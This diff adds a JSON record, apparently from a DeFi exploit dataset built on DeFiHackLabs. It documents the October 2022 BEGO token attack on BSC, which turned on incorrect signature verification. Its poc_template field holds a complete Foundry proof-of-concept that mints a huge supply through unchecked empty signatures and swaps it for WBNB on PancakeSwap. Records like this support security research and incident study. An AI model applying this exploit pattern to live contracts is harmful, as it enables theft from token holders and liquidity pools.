@@ -1,0 +1,27 @@
+{
+  "id": "defihack_20221020_bego",
+  "slug": "bego_incorrectsignat",
+  "vuln_type": "Incorrect signature verification",
+  "protocol_name": "BEGO",
+  "attack_date": "2022-10-20",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "BEGO - Incorrect signature verification",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~12 WBNB\n// Attacker : 0xde01f6Ce91E4F4bdB94BB934d30647d72182320F\n// Attack Contract : 0x08a525104Ea2A92aBbcE8e4e61C667eED56f3B42\n// Vulnerable Contract : 0xc342774492b54ce5F8ac662113ED702Fc1b34972\n// Attack Tx : https://bscscan.com/tx/0x9f4ef3cc55b016ea6b867807a09f80d1b2e36f6cd6fccfaf0182f46060332c57\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/token/0xc342774492b54ce5f8ac662113ed702fc1b34972#code#L1257\n\n// @Analysis\n// Twitter alert by Ancilia : https://twitter.com/AnciliaInc/status/1582828751250784256\n// Twitter alert by Peckshield : https://twitter.com/peckshield/status/1582892058800685058\n\ninterface BEGO20 is IERC20 {\n    function mint(uint256, string memory, address, bytes32[] memory, bytes32[] memory, uint8[] memory) external;\n}\n\ncontract ContractTest is Test {\n    BEGO20 constant BEGO_TOKEN = BEGO20(0xc342774492b54ce5F8ac662113ED702Fc1b34972);\n    IWBNB constant WBNB_TOKEN = IWBNB(payable(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c));\n    Uni_Router_V2 constant PS_ROUTER = Uni_Router_V2(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 22_315_679);\n        // Adding labels to improve stack traces' readability\n        vm.label(address(WBNB_TOKEN), \"WBNB\");\n        vm.label(address(BEGO_TOKEN), \"BEGO\");\n        vm.label(address(PS_ROUTER), \"PS_ROUTER\");\n        vm.label(0x88503F48e437a377f1aC2892cBB3a5b09949faDd, \"WBNB_BEGO_PAIR\");\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\n            \"[Start] Attacker WBNB balance before exploit\", WBNB_TOKEN.balanceOf(address(this)), 18\n        );\n\n        bytes32[] memory _r = new bytes32[](0);\n        bytes32[] memory _s = new bytes32[](0);\n        uint8[] memory _v = new uint8[](0);\n        // Actual payload exploiting the vulnerability in the `mint()` function\n        BEGO_TOKEN.mint(1_000_000_000_000 * 1e18, \"t\", address(this), _r, _s, _v);\n\n        // Swap all minted BEGO to WBNB via PancakeSwap for profit dumping the price\n        _BEGOToWBNB();\n\n        emit log_named_decimal_uint(\n            \"[End] Attacker WBNB balance after exploit\", WBNB_TOKEN.balanceOf(address(this)), 18\n        );\n    }\n\n    /**\n     * Auxiliary function to swap all BEGO to WBNB\n     */\n    function _BEGOToWBNB() internal {\n        BEGO_TOKEN.approve(address(PS_ROUTER), type(uint256).max);\n        address[] memory path = new address[](2);\n        path[0] = address(BEGO_TOKEN);\n        path[1] = address(WBNB_TOKEN);\n        PS_ROUTER.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            BEGO_TOKEN.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2022-10/BEGO_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false
+  }
+}
